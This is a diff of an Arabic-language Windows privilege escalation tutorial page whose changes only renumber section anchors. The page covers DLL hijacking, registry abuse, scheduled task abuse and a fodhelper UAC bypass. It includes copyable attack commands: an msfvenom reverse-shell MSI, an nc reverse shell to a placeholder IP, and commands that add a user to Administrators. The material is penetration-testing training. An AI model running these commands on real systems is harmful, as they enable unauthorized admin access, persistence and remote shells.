-<h3 id="Windows-Local-PrivEsc-s88">برامج GUI شغالة كـ SYSTEM (Insecure GUI Apps) <a class="anchor" href="#Windows-Local-PrivEsc-s88" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s89">برامج GUI شغالة كـ SYSTEM (Insecure GUI Apps) <a class="anchor" href="#Windows-Local-PrivEsc-s89" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>tasklist /v /fi &quot;username eq system&quot; | findstr /v /i &quot;svchost csrss winlogon services lsass smss&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> لو فيه برنامج بواجهة (GUI) شغال كـ SYSTEM وإنت تقدر تتعامل معاه (RDP / console)‏،‏ دوّر على أي نافذة <strong>File ‏→‏ Open / Save As</strong>‏:‏ اكتب في الـ address bar <code>C:\Windows\System32\cmd.exe</code> واضغط Enter (أو كليك يمين ‏←‏ Open) ‏←‏ cmd يفتح كـ SYSTEM لأنه ابن الـ process ده‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s89">Drivers <a class="anchor" href="#Windows-Local-PrivEsc-s89" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s90">Drivers <a class="anchor" href="#Windows-Local-PrivEsc-s90" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>driverquery /v /fo list
 Get-CimInstance Win32_PnPSignedDriver | select DeviceName,DriverVersion,Manufacturer | ?{ $_.Manufacturer -notmatch 'Microsoft' }</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> drivers من شركات تانية (third-party) ممكن يكون فيها ثغرات معروفة (CVE) بتديك kernel code execution‏.‏ ابحث عن اسم الـ driver ونسخته‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s90">Windows Subsystem for Linux (WSL) <a class="anchor" href="#Windows-Local-PrivEsc-s90" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s91">Windows Subsystem for Linux (WSL) <a class="anchor" href="#Windows-Local-PrivEsc-s91" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>wsl --list --verbose
 wsl whoami
 wsl -u root id
@@ -969,10 +1024,10 @@ dir \\wsl$\</code></pre></div>
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> <code>netstat -ano | findstr LISTENING</code> ‏←‏ <code>127.0.0.1:8080</code> بتاع process شغال كـ SYSTEM (لوحة إدارة لبرنامج backup) ‏←‏ port forward (<code>ssh -L 8080:127.0.0.1:8080</code> أو chisel) ‏←‏ الباسورد الافتراضي شغال ‏←‏ فيها خيار &quot;run script before backup&quot; ‏←‏ أمر كـ SYSTEM‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s91"><span class="num">9‏.‏</span> DLL Hijacking <a class="anchor" href="#Windows-Local-PrivEsc-s91" aria-label="لينك القسم ده">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s92">الفكرة <a class="anchor" href="#Windows-Local-PrivEsc-s92" aria-label="لينك القسم ده">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s92"><span class="num">9‏.‏</span> DLL Hijacking <a class="anchor" href="#Windows-Local-PrivEsc-s92" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s93">الفكرة <a class="anchor" href="#Windows-Local-PrivEsc-s93" aria-label="لينك القسم ده">#</a></h3>
 <p>لما برنامج بيحمّل DLL <strong>من غير مسار كامل</strong> (مثلًا <code>LoadLibrary(&quot;helper.dll&quot;)</code>)‏،‏ ويندوز بيدوّر عليها في فولدرات بترتيب معيّن‏.‏ لو تقدر تحط DLL بنفس الاسم في فولدر <strong>بيتدوّر فيه قبل</strong> مكان الـ DLL الحقيقي (أو الـ DLL أصلًا مش موجودة)‏،‏ البرنامج هيحمّل الـ DLL بتاعتك ويتنفذ كودك <strong>بصلاحيات البرنامج</strong>‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s93">ترتيب البحث (SafeDllSearchMode مفعّل – الافتراضي) <a class="anchor" href="#Windows-Local-PrivEsc-s93" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s94">ترتيب البحث (SafeDllSearchMode مفعّل – الافتراضي) <a class="anchor" href="#Windows-Local-PrivEsc-s94" aria-label="لينك القسم ده">#</a></h3>
 <figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
     A[&quot;1. فولدر البرنامج نفسه (Application Directory)&quot;] --&gt; B[&quot;2. System Directory – C:\Windows\System32&quot;]
     B --&gt; C[&quot;3. 16-bit System Directory – C:\Windows\System&quot;]
@@ -987,7 +1042,7 @@ dir \\wsl$\</code></pre></div>
 <li><strong>DLL مش موجودة أصلًا (Phantom DLL)‏:‏</strong> البرنامج بيدوّر على DLL مش موجودة في أي مكان ‏←‏ بيوصل لحد الـ PATH‏.‏ لو فيه فولدر في الـ PATH قابل للكتابة (زي <code>C:\Python27\</code>) ‏←‏ حطها هناك‏.‏</li>
 <li><strong>فولدر قابل للكتابة جوه System32</strong> (بعد SeManageVolume مثلًا)‏.‏</li>
 </ol>
-<h3 id="Windows-Local-PrivEsc-s94">إزاي تلاقي DLL ناقصة؟ (Process Monitor) <a class="anchor" href="#Windows-Local-PrivEsc-s94" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s95">إزاي تلاقي DLL ناقصة؟ (Process Monitor) <a class="anchor" href="#Windows-Local-PrivEsc-s95" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/procmon">Microsoft Sysinternals Process Monitor</a></p>
 <p class="k k-note"><strong>الخطوات‏:‏</strong> شغّل Procmon (على جهاز تجربة عليه نفس البرنامج لأنه محتاج admin) وحط الفلاتر‏:‏</p>
 <ul>
@@ -998,7 +1053,7 @@ dir \\wsl$\</code></pre></div>
 <p>كل سطر = مكان البرنامج دوّر فيه على DLL وملقاهاش‏.‏ لو المكان ده إنت تقدر تكتب فيه على الجهاز الهدف ‏←‏ ثغرة‏.‏</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">الـ PATH فيه فولدرات قابلة للكتابة؟</bdi></span>
 $env:Path -split ';' | %{ if ($_ -and (Test-Path $_)) { icacls $_ | Select-String &quot;Users|Everyone|Authenticated&quot; } }</code></pre></div>
-<h3 id="Windows-Local-PrivEsc-s95">كتابة الـ DLL <a class="anchor" href="#Windows-Local-PrivEsc-s95" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s96">كتابة الـ DLL <a class="anchor" href="#Windows-Local-PrivEsc-s96" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c">// <bdi dir="rtl">malicious-lib.c – لو عارف اسم الـ function اللي البرنامج بيناديها</bdi></span>
 #include &lt;windows.h&gt;
 #include &lt;stdlib.h&gt;
@@ -1027,42 +1082,42 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpReserved) {
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> خدمة <code>VendorUpdater</code> (SYSTEM‏،‏ واليوزر يقدر يعمل لها restart) ‏←‏ Procmon‏:‏ بتدوّر على <code>version.dll</code> في <code>C:\Program Files\Vendor\</code> ‏←‏ <code>NAME NOT FOUND</code> ‏←‏ <code>icacls &quot;C:\Program Files\Vendor&quot;</code> ‏←‏ <code>BUILTIN\Users:(W)</code> ‏←‏ DLL بتضيف يوزرك لـ Administrators في <code>DllMain</code> ‏←‏ <code>sc stop VendorUpdater</code> و <code>sc start VendorUpdater</code> ‏←‏ local admin‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s96"><span class="num">10‏.‏</span> Registry Abuse <a class="anchor" href="#Windows-Local-PrivEsc-s96" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s97"><span class="num">10‏.‏</span> Registry Abuse <a class="anchor" href="#Windows-Local-PrivEsc-s97" aria-label="لينك القسم ده">#</a></h2>
 <blockquote>
 <p class="k k-warn"><strong>ملاحظة مهمة‏:‏</strong> أغلب الـ keys تحت <code>HKLM</code> محتاجة admin عشان تكتب فيها‏.‏ فالتكنيكات دي بتبقى <strong>privesc</strong> بس لو الـ ACL على الـ key ضعيف (اتشيّك بـ <code>Get-Acl</code> أو <code>accesschk -kw</code>)‏،‏ وإلا بتبقى <strong>persistence</strong> بعد ما تبقى admin‏.‏</p>
 </blockquote>
-<h3 id="Windows-Local-PrivEsc-s97">10.1 AlwaysInstallElevated <a class="anchor" href="#Windows-Local-PrivEsc-s97" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s98">10.1 AlwaysInstallElevated <a class="anchor" href="#Windows-Local-PrivEsc-s98" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> policy بتخلي أي ملف <strong>MSI</strong> يتسطب بصلاحيات <strong>SYSTEM</strong> حتى لو اللي شغّله يوزر عادي‏.‏ <strong>لازم القيمتين = 1</strong> (HKLM و HKCU الاتنين) وإلا مش هتشتغل‏.‏</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=&lt;IP&gt; LPORT=&lt;PORT&gt; -f msi -o evil.msi</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>msiexec /quiet /qn /i C:\Users\Public\evil.msi</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بتعمل MSI فيه payload وتسطبه‏.‏ <code>/quiet /qn</code> من غير أي واجهة‏.‏ بديل من غير msfvenom‏:‏ <code>Write-UserAddMSI</code> من PowerUp (بيعمل MSI بيضيف يوزر أدمن)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s98">10.2 Service ImagePath <a class="anchor" href="#Windows-Local-PrivEsc-s98" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s99">10.2 Service ImagePath <a class="anchor" href="#Windows-Local-PrivEsc-s99" aria-label="لينك القسم ده">#</a></h3>
 <p class="k k-note">اتشرح في <strong>7.4 Weak Service Registry Permissions</strong>‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s99">10.3 AppInit_DLLs <a class="anchor" href="#Windows-Local-PrivEsc-s99" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s100">10.3 AppInit_DLLs <a class="anchor" href="#Windows-Local-PrivEsc-s100" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot; -Name LoadAppInit_DLLs,AppInit_DLLs,RequireSignedAppInit_DLLs
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot; -Name &quot;LoadAppInit_DLLs&quot; -Value 1
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot; -Name &quot;AppInit_DLLs&quot; -Value &quot;C:\Path\To\Library1.dll;C:\Path\To\Library2.dll&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> الـ DLLs اللي في <code>AppInit_DLLs</code> بتتحمّل في <strong>كل process بيحمّل <code>user32.dll</code></strong> (يعني تقريبًا كل برنامج بواجهة)‏.‏ <code>LoadAppInit_DLLs=1</code> بيفعّل الميزة‏.‏ ⚠️ من Windows 8 الميزة <strong>بتتقفل تلقائي لو Secure Boot شغال</strong>‏،‏ و <code>RequireSignedAppInit_DLLs=1</code> بيطلب DLLs موقّعة‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s100">10.4 Run / RunOnce <a class="anchor" href="#Windows-Local-PrivEsc-s100" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s101">10.4 Run / RunOnce <a class="anchor" href="#Windows-Local-PrivEsc-s101" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run&quot;
 Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce&quot;
 Get-ItemProperty -Path &quot;HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run&quot;
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run&quot; -Name &quot;Updater&quot; -Value &quot;C:\Users\Public\evil.exe&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> البرامج اللي هنا بتشتغل أول ما أي يوزر يعمل login‏،‏ <strong>بصلاحيات اليوزر ده</strong>‏.‏ 🎯 الـ privesc هنا‏:‏ لو <strong>الـ exe</strong> المذكور في <code>HKLM\...\Run</code> قابل للكتابة (<code>icacls</code>)‏،‏ استبدله واستنى أدمن يعمل login ‏←‏ كودك يشتغل بصلاحياته‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s101">10.4.1 Startup Folder <a class="anchor" href="#Windows-Local-PrivEsc-s101" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s102">10.4.1 Startup Folder <a class="anchor" href="#Windows-Local-PrivEsc-s102" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>icacls &quot;C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp&quot;         <span class="c"> # <bdi dir="rtl">كل اليوزرز</bdi></span>
 dir &quot;C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp&quot;
 dir &quot;$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup&quot;              <span class="c"> # <bdi dir="rtl">اليوزر الحالي</bdi></span>
 copy C:\Users\Public\evil.exe &quot;C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> أي ملف (exe / bat / lnk) في فولدر الـ <strong>StartUp</strong> بيشتغل لما اليوزر يعمل login‏.‏ فولدر <code>ProgramData\...\StartUp</code> بيتطبق على <strong>كل اليوزرز</strong> — لو قابل للكتابة (<code>BUILTIN\Users:(W)</code> أو <code>(F)</code>)‏،‏ حط فيه payload واستنى أدمن يعمل login‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s102">10.4.2 Autoruns (كل أماكن التشغيل التلقائي) <a class="anchor" href="#Windows-Local-PrivEsc-s102" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s103">10.4.2 Autoruns (كل أماكن التشغيل التلقائي) <a class="anchor" href="#Windows-Local-PrivEsc-s103" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/autoruns">Microsoft Sysinternals Autoruns</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\autorunsc64.exe -accepteula -a * -c -h -s &gt; autoruns.csv
 Get-CimInstance Win32_StartupCommand | select Name,Command,Location,User</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <strong>Autoruns</strong> بيجمع كل حاجة بتشتغل أوتوماتيك (Run keys‏،‏ Startup‏،‏ services‏،‏ tasks‏،‏ drivers‏،‏ Winlogon‏،‏ AppInit‏،‏ COM ...) في مكان واحد‏.‏ اتشيّك على كل <code>Command</code> لو الملف بتاعه قابل للكتابة‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s103">10.4.3 COM Hijacking / COM DLL Overwriting <a class="anchor" href="#Windows-Local-PrivEsc-s103" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s104">10.4.3 COM Hijacking / COM DLL Overwriting <a class="anchor" href="#Windows-Local-PrivEsc-s104" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">COM objects بتتحمّل من DLL قابلة للكتابة؟</bdi></span>
 Get-ChildItem &quot;HKLM:\SOFTWARE\Classes\CLSID&quot; -ErrorAction SilentlyContinue | %{ (Get-ItemProperty &quot;$($_.PSPath)\InprocServer32&quot; -ErrorAction SilentlyContinue).'(default)' } | ?{ $_ -and $_ -notmatch 'System32|SysWOW64' } | sort -Unique</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> COM objects معرّفة بـ CLSID وبيتحدد لها DLL في <code>InprocServer32</code>‏.‏ طريقتين‏:‏</p>
@@ -1070,12 +1125,12 @@ Get-ChildItem &quot;HKLM:\SOFTWARE\Classes\CLSID&quot; -ErrorAction SilentlyCont
 <li><strong>COM DLL Overwriting‏:‏</strong> لو الـ DLL نفسها قابلة للكتابة وبيستخدمها process مميز ‏←‏ استبدلها‏.‏</li>
 <li><strong>COM Hijacking‏:‏</strong> ويندوز بيدوّر في <code>HKCU\Software\Classes\CLSID</code> <strong>قبل</strong> <code>HKLM</code>‏.‏ لو process مميز (بس شغال في session اليوزر بتاعك) بيحمّل CLSID معيّن‏،‏ تعمله نسخة في HKCU تشاور على DLL بتاعتك‏.‏ (غالبًا persistence أو UAC bypass أكتر منه privesc)‏.‏ استخدم <strong>Procmon</strong> بفلتر <code>Result = NAME NOT FOUND</code> و <code>Path contains InprocServer32</code> عشان تلاقي CLSIDs بتتدوّر في HKCU ومش موجودة‏.‏</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s104">10.5 Winlogon (Shell / Userinit) <a class="anchor" href="#Windows-Local-PrivEsc-s104" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s105">10.5 Winlogon (Shell / Userinit) <a class="anchor" href="#Windows-Local-PrivEsc-s105" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; | select Shell,Userinit
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; -Name &quot;Shell&quot; -Value &quot;explorer.exe, C:\Users\Public\evil.exe&quot;
 Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; -Name &quot;Shell&quot; -Value &quot;explorer.exe&quot;    <span class="c"> # <bdi dir="rtl">رجّعها</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <code>Shell</code> هو البرنامج اللي بيشتغل كواجهة بعد الـ login (الافتراضي <code>explorer.exe</code>)‏،‏ و <code>Userinit</code> بيشتغل قبله‏.‏ لو حطيت برنامجك بعد <code>explorer.exe</code> بفاصلة بيشتغل الاتنين مع كل login‏.‏ لو غيّرتها لـ <code>cmd.exe</code> بس‏،‏ اليوزر هيلاقي cmd بدل الـ desktop (واضح جدًا)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s105">10.6 Registry Hives (للمعرفة) <a class="anchor" href="#Windows-Local-PrivEsc-s105" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s106">10.6 Registry Hives (للمعرفة) <a class="anchor" href="#Windows-Local-PrivEsc-s106" aria-label="لينك القسم ده">#</a></h3>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>الـ Key</th>
 <th>الملف على الديسك</th>
@@ -1121,7 +1176,7 @@ Set-ItemProperty -Path &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> <code>reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code> = 1 و<strong>نفس القيمة في HKCU</strong> ‏←‏ MSI بيضيف يوزرك لـ Administrators ‏←‏ <code>msiexec /quiet /qn /i C:\Temp\add.msi</code> ‏←‏ اتسطب كـ SYSTEM ‏←‏ local admin‏.‏ لو مفتاح واحد بس = 1 الهجوم <strong>مش هيشتغل</strong>‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s106"><span class="num">11‏.‏</span> Scheduled Tasks <a class="anchor" href="#Windows-Local-PrivEsc-s106" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s107"><span class="num">11‏.‏</span> Scheduled Tasks <a class="anchor" href="#Windows-Local-PrivEsc-s107" aria-label="لينك القسم ده">#</a></h2>
 <figure><img src="images/diag-lpe-schtask.png" alt="Scheduled task abuse" width="1500" height="606" loading="lazy" decoding="async"><figcaption>الـ task شغال كـ <strong>SYSTEM</strong>‏،‏ بس الملف اللي بيشغّله <strong>writable</strong>‏:‏ (1) <code>schtasks /query /v</code> ‏←‏ (2) <code>icacls</code> ‏←‏ <code>Users:(M)</code> ‏←‏ (3) ضيف أمرك ‏←‏ (4-5) أول trigger ‏←‏ أمرك اشتغل كـ SYSTEM‏.‏</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ScheduledTask | ?{ $_.TaskPath -notlike &quot;\Microsoft*&quot; } | select TaskName,TaskPath,State
 schtasks /query /fo LIST /v
@@ -1144,8 +1199,8 @@ Add-Content &quot;C:\Scripts\backup.ps1&quot; &quot;`nnet localgroup administrat
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> task اسمه <code>DailyCleanup</code> كـ SYSTEM بيشغّل <code>C:\Scripts\cleanup.ps1</code> كل ساعة ‏←‏ <code>icacls C:\Scripts\cleanup.ps1</code> ‏←‏ <code>BUILTIN\Users:(M)</code> ‏←‏ <code>Add-Content C:\Scripts\cleanup.ps1 &#39;net localgroup administrators corp\student1 /add&#39;</code> ‏←‏ بعد ساعة إنت أدمن ‏←‏ <strong>رجّع السكريبت زي ما كان</strong>‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s107"><span class="num">12‏.‏</span> UAC Bypass <a class="anchor" href="#Windows-Local-PrivEsc-s107" aria-label="لينك القسم ده">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s108">الفكرة <a class="anchor" href="#Windows-Local-PrivEsc-s108" aria-label="لينك القسم ده">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s108"><span class="num">12‏.‏</span> UAC Bypass <a class="anchor" href="#Windows-Local-PrivEsc-s108" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s109">الفكرة <a class="anchor" href="#Windows-Local-PrivEsc-s109" aria-label="لينك القسم ده">#</a></h3>
 <p><strong>UAC</strong> بيخلي حتى الأدمن يشتغل بـ token <strong>Medium Integrity</strong> (صلاحيات عادية)‏،‏ ولما يحتاج صلاحيات أعلى بيطلع prompt‏.‏ الـ UAC bypass معناه‏:‏ إنت <strong>already أدمن</strong> بس عايز توصل لـ <strong>High Integrity</strong> من غير ما الـ prompt يظهر‏.‏ (مايكروسوفت مش بتعتبر UAC حد أمني)‏.‏</p>
 <figure><img src="images/diag-lpe-uac.png" alt="UAC bypass بـ fodhelper" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) أمرك في <code>HKCU\Software\Classes\ms-settings\Shell\Open\command</code> ‏←‏ (2) <code>fodhelper.exe</code> بيعمل auto-elevate من غير prompt ‏←‏ (3) بيقرا الـ handler من HKCU الأول ‏←‏ (4) أمرك اشتغل <strong>High integrity</strong>‏.‏ للأدمنز بس‏،‏ ومش شغال مع &quot;Always notify&quot;‏.‏</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>whoami /groups | findstr /i &quot;Label&quot;          <span class="c"> # <bdi dir="rtl">Medium Mandatory Level = محتاج bypass</bdi></span>
@@ -1181,11 +1236,11 @@ reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System /v Cons
 <td>يطلب موافقة للبرامج اللي مش من ويندوز بس <strong>(الافتراضي)</strong></td>
 </tr>
 </tbody></table></div>
-<h3 id="Windows-Local-PrivEsc-s109">مستوى 0 – مفيش prompt <a class="anchor" href="#Windows-Local-PrivEsc-s109" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s110">مستوى 0 – مفيش prompt <a class="anchor" href="#Windows-Local-PrivEsc-s110" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Start-Process -FilePath &quot;powershell.exe&quot; -Verb RunAs
 Start-Process -FilePath &quot;C:\Users\Public\nc64.exe&quot; -ArgumentList &quot;&lt;IP&gt; &lt;PORT&gt; -e cmd.exe&quot; -Verb RunAs -WindowStyle Hidden</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <code>-Verb RunAs</code> = &quot;Run as administrator&quot;‏،‏ وبما إن مفيش prompt بيترفع على طول‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s110">مستوى 5 (الافتراضي) – fodhelper <a class="anchor" href="#Windows-Local-PrivEsc-s110" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s111">مستوى 5 (الافتراضي) – fodhelper <a class="anchor" href="#Windows-Local-PrivEsc-s111" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/hfiref0x/UACME"><svg aria-hidden="true"><use href="#i-git"/></svg>hfiref0x/UACME</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>New-Item -Path 'HKCU:\Software\Classes\ms-settings\shell\open\command' -Force
 Set-ItemProperty -Path 'HKCU:\Software\Classes\ms-settings\shell\open\command' -Name 'DelegateExecute' -Value '' -Type String
@@ -1195,13 +1250,13 @@ Start-Process &quot;C:\Windows\System32\fodhelper.exe&quot; -WindowStyle Hidden
 <span class="c"># <bdi dir="rtl">تنظيف</bdi></span>
 Remove-Item -Path 'HKCU:\Software\Classes\ms-settings' -Recurse -Force</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <code>fodhelper.exe</code> برنامج ويندوز موقّع وعنده <strong>auto-elevate</strong> (بيترفع لـ High من غير prompt في المستوى 5)‏.‏ لما بيشتغل بيفتح <code>ms-settings:</code>‏،‏ وويندوز بيدوّر على handler للبروتوكول ده في <strong>HKCU أولًا</strong> (اللي إنت تقدر تكتب فيه من غير admin) قبل HKCR‏.‏ فبتحط أمرك هناك‏،‏ وتشغّل fodhelper‏،‏ فيتنفذ أمرك <strong>High Integrity</strong>‏.‏ ⚠️ Defender بيكشف الـ key ده دلوقتي‏.‏ مشروع <strong>UACME</strong> فيه عشرات التكنيكات التانية‏.‏ مش بيشتغل في المستويين 1 و 2‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s111">مستويات 1-4 <a class="anchor" href="#Windows-Local-PrivEsc-s111" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s112">مستويات 1-4 <a class="anchor" href="#Windows-Local-PrivEsc-s112" aria-label="لينك القسم ده">#</a></h3>
 <p class="k k-note"><strong>الشرح‏:‏</strong> الـ auto-elevate bypasses مش بتشتغل‏.‏ محتاج طريق تاني زي <strong>AlwaysInstallElevated</strong> (10.1) لو مفعّل‏،‏ أو استغلال service / task بيشتغل كـ SYSTEM‏.‏</p>
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> shell كـ <code>corp\helpdesk</code> (عضو في local Administrators)‏،‏ بس <code>whoami /groups</code> بيقول <strong>Medium Mandatory Level</strong> ‏←‏ <code>reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /ve /d &quot;cmd.exe /c &lt;command&gt;&quot; /f</code> و <code>reg add ... /v DelegateExecute /f</code> ‏←‏ <code>fodhelper.exe</code> ‏←‏ الأمر اشتغل <strong>High</strong> ‏←‏ <code>reg delete HKCU\Software\Classes\ms-settings /f</code>‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s112"><span class="num">13‏.‏</span> Windows Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s112" aria-label="لينك القسم ده">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s113">أنواع الـ Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s113" aria-label="لينك القسم ده">#</a></h3>
